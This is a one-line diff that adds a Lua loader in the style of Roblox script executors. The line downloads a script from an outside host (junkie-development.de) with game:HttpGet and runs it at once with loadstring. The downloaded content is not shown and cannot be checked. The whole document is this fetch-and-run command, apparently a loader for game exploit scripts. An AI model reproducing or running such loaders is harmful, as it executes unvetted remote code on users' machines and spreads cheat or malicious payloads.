@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.junkie-development.de/api/v1/luascripts/public/da24ad1b54474b3c89cab763bab4de003cf4c592147869e6d3c41d440f5b4695/download"))()
